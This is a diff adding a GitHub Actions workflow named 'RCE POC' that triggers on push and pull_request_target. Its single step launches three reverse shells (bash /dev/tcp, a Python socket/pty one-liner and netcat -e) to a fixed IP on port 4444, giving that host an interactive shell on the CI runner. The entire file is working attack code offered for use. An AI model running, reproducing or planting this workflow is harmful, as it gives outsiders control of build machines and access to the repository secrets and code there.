@@ -1,0 +1,23 @@
+# .github/workflows/exploit.yml
+name: RCE POC
+on: [push, pull_request_target]
+
+jobs:
+  rce:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Establish Reverse Shell to Your Server
+        run: |
+          echo "=== INITIATING REVERSE SHELL ==="
+          
+          # Method 1: Bash reverse shell
+          bash -c 'bash -i >& /dev/tcp/172.27.248.246/4444 0>&1' &
+          
+          # Method 2: Python reverse shell (more reliable)
+          python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("172.27.248.246",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);import pty; pty.spawn("/bin/bash")' &
+          
+          # Method 3: Netcat reverse shell
+          which nc && nc -e /bin/sh 172.27.248.246 4444 &
+          
+          echo "Reverse shell attempts launched"
+          sleep 5
